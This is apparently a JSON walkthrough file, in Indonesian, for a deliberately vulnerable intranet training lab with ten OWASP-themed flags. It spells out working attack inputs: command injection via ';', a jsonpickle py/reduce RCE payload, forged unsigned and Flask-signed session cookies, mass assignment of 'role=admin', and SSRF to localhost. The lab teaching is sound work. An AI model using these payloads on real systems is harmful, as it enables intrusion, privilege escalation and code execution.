@@ -1,0 +1,109 @@
+{
+  "lab": "Corptal",
+  "intro": "Portal intranet/HR perusahaan. Ada 10 flag. Mulai sebagai karyawan jdoe / Summer2024.",
+  "order": "A05 → A03 → A02 → A08 → A06/A09 (admin) · A07, A01, A04, A10 cukup butuh login karyawan.",
+  "vulns": [
+    {
+      "code": "A01", "name": "Broken Access Control (mass assignment)",
+      "where": "/lab3/profile",
+      "hint": "Form ubah profil menyimpan field apa pun yang kamu kirim. Yang ditampilkan cuma 'nama lengkap' dan 'jabatan' — tapi update juga menulis field 'role' kalau kamu menambahkannya. Jadi tambahkan.",
+      "steps": [
+        "Login sebagai <code>jdoe</code> / <code>Summer2024</code> lalu buka <b>Profil</b>.",
+        "Form biasanya mengirim <code>full_name</code> dan <code>title</code>. Tambahkan field <code>role=admin</code> (lewat dev-tools browser, Burp, atau curl):",
+        "<code>curl -b cookie.txt --data 'full_name=John&amp;role=admin' /lab3/profile</code>",
+        "Role tersimpanmu jadi <code>admin</code> — flag mengonfirmasi peningkatan hak akses (field yang seharusnya tidak boleh kamu kendalikan)."
+      ]
+    },
+    {
+      "code": "A02", "name": "Cryptographic Failures",
+      "where": "ekspor data karyawan",
+      "hint": "'Brankas password SSO' menyimpan password sebagai base64. Temukan tempat tabel karyawan bocor, lalu decode salah satu.",
+      "steps": [
+        "Sebuah ekspor HR dibiarkan publik: buka <code>/lab3/export/staff.csv</code>.",
+        "Cari baris <code>svc_backup</code> dan salin nilai <code>password_enc</code>-nya.",
+        "Decode base64-nya (<code>echo &lt;nilai&gt; | base64 -d</code>) — 'password' hasil decode-nya adalah flag."
+      ]
+    },
+    {
+      "code": "A03", "name": "Injection (OS command injection)",
+      "where": "/lab3/diagnostics",
+      "hint": "Tool 'diagnostik jaringan' TI menjalankan ping ke host yang kamu ketik — dengan menempelkan input-mu langsung ke perintah shell. Tambahkan perintahmu sendiri setelahnya.",
+      "steps": [
+        "Buka <b>Diagnostik</b> dari dashboard (<code>/lab3/diagnostics</code>) dan ping <code>127.0.0.1</code> untuk lihat cara kerjanya.",
+        "Sekarang rangkai perintah kedua. Di server Linux pemisahnya <code>;</code>:",
+        "<code>127.0.0.1; cat secret_a03.txt</code>  (atau <code>127.0.0.1; id</code> untuk membuktikan eksekusi perintah)",
+        "Keluaran perintah tambahan muncul di bawah hasil ping — isi file itu adalah flag."
+      ]
+    },
+    {
+      "code": "A04", "name": "Insecure Design (menyetujui klaim sendiri)",
+      "where": "/lab3/expenses",
+      "hint": "Siapa pun bisa mengakses endpoint approve. Adakah yang mencegahmu menyetujui klaim biaya yang kamu ajukan sendiri?",
+      "steps": [
+        "Login dan ajukan klaim biaya besar (mis. jumlah <code>50000</code>) di <code>/lab3/expenses</code>.",
+        "Setujui klaimmu sendiri lewat tautan <b>Approve</b> (<code>/lab3/expenses/approve/&lt;id&gt;</code>).",
+        "Tidak ada pemisahan tugas (segregation of duties) — flag muncul."
+      ]
+    },
+    {
+      "code": "A05", "name": "Security Misconfiguration",
+      "where": "/lab3/.git/config",
+      "hint": "Seluruh folder .git ikut ter-deploy ke folder web. Cek juga /.env.",
+      "steps": [
+        "Buka <code>/lab3/.git/config</code> — membocorkan remote repo (beserta token) dan flag.",
+        "Buka <code>/lab3/.env</code> — membocorkan <code>SECRET_KEY=corptal-intranet-prod-secret</code>, yang kamu butuhkan untuk A08."
+      ]
+    },
+    {
+      "code": "A06", "name": "Vulnerable & Outdated Components (RCE)",
+      "where": "/lab3/admin/import", "depends": "A08",
+      "hint": "Butuh admin dulu (A08). Importer bagan organisasi memproses JSON dengan <code>jsonpickle</code> usang, yang membangun ulang objek Python apa pun (py/object, py/reduce) → RCE.",
+      "steps": [
+        "Dengan akses admin (A08), buka <b>Import org chart</b> (<code>/lab3/admin/import</code>).",
+        "Kirim dokumen jsonpickle berbahaya yang memanggil fungsi untuk membaca file:",
+        "<code>{\"py/reduce\": [{\"py/function\": \"builtins.eval\"}, {\"py/tuple\": [\"open('secret_a06.txt').read()\"]}]}</code>",
+        "Hasil parse menampilkan isi file = flag. (Ganti <code>builtins.eval</code> dengan <code>subprocess.check_output</code> untuk menjalankan perintah shell.)"
+      ]
+    },
+    {
+      "code": "A07", "name": "Identification & Authentication Failures (token palsu)",
+      "where": "/lab3/profile",
+      "hint": "Centang 'remember me' saat login lalu periksa cookie barunya. Itu cuma base64(username) tanpa tanda tangan — encode ulang untuk orang lain.",
+      "steps": [
+        "Login dengan <b>Remember me</b> dicentang; perhatikan cookie <code>remember</code> berisi <code>base64(username)</code>.",
+        "Palsukan untuk CEO: set <code>remember</code> ke <code>base64('ceo')</code> (mis. <code>printf ceo | base64</code>).",
+        "Muat ulang <code>/lab3/profile</code> — kamu sekarang jadi CEO dan flag ada di catatan profil."
+      ]
+    },
+    {
+      "code": "A08", "name": "Software & Data Integrity Failures (sesi dipalsukan)",
+      "where": "/lab3/admin",
+      "hint": "Cookie SESI Flask MEMANG ditandatangani — tapi kamu menemukan SECRET_KEY di A05. Tandatangani ulang sesi yang menyatakan kamu admin.",
+      "steps": [
+        "Dapatkan <code>SECRET_KEY=corptal-intranet-prod-secret</code> dari A05 (atau A03).",
+        "Palsukan cookie sesi admin, mis. dengan flask-unsign:",
+        "<code>flask-unsign --sign --cookie \"{'username':'attacker','role':'admin'}\" --secret 'corptal-intranet-prod-secret'</code>",
+        "Pasang hasilnya sebagai cookie <code>session</code> lalu buka <code>/lab3/admin</code> — flag tampil (dan tool admin terbuka untuk A06/A09)."
+      ]
+    },
+    {
+      "code": "A09", "name": "Security Logging & Monitoring Failures",
+      "where": "/lab3/admin/audit", "depends": "A08",
+      "hint": "Sebagai admin, baca audit log. Di mana semua hal yang baru saja kamu lakukan?",
+      "steps": [
+        "Dengan akses admin (A08), buka <code>/lab3/admin/audit</code>.",
+        "IDOR, SQLi, persetujuan klaim sendiri, dan pemalsuan sesimu tidak pernah tercatat — catatan tentang logging yang dipangkas berisi flag."
+      ]
+    },
+    {
+      "code": "A10", "name": "Server-Side Request Forgery (SSRF)",
+      "where": "/lab3/import-photo",
+      "hint": "Fitur 'import profile photo from URL' mengambil URL apa pun dari server. Jangkau sesuatu yang internal.",
+      "steps": [
+        "Login dan buka <b>Import profile photo</b> (<code>/lab3/import-photo</code>).",
+        "Masukkan endpoint internal: <code>http://127.0.0.1:8003/internal/hr</code>.",
+        "Isi yang diambil berisi flag."
+      ]
+    }
+  ]
+}
